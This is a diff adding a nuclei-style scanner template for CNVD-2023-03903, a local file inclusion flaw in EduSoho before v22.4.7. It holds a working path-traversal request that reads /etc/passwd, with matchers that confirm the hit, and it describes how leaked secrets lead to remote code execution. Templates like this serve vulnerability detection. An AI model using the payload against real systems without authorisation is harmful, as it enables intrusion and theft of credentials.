@@ -1,0 +1,37 @@
+id: CNVD-2023-03903
+name: EduSoho < v22.4.7 - Local File Inclusion
+author: s4e-io
+severity: high
+description: The edusoho education and training system <v22.4.7 has unauthorized file reading vulnerability. Through this vulnerability, an attacker can read the contents of the config/parameters.yml file and obtain sensitive information such as the secret value saved in the file and database account password. After the secret value is obtained, an attacker can implement RCE with symfony _fragment routing.
+tags:
+- cnvd
+- cnvd2023
+- lfi
+- edushoho
+- vuln
+- nuclei
+references:
+- https://blog.csdn.net/qq_41904294/article/details/135007351
+- https://github.com/gobysec/GobyVuls/blob/master/CNVD-2023-03903.md
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /export/classroom-course-statistics?fileNames[]=../../../../../../../etc/passwd HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: dsl
+    dsl:
+    - contains(content_type, "text/csv")
+  - type: status
+    status:
+    - 200
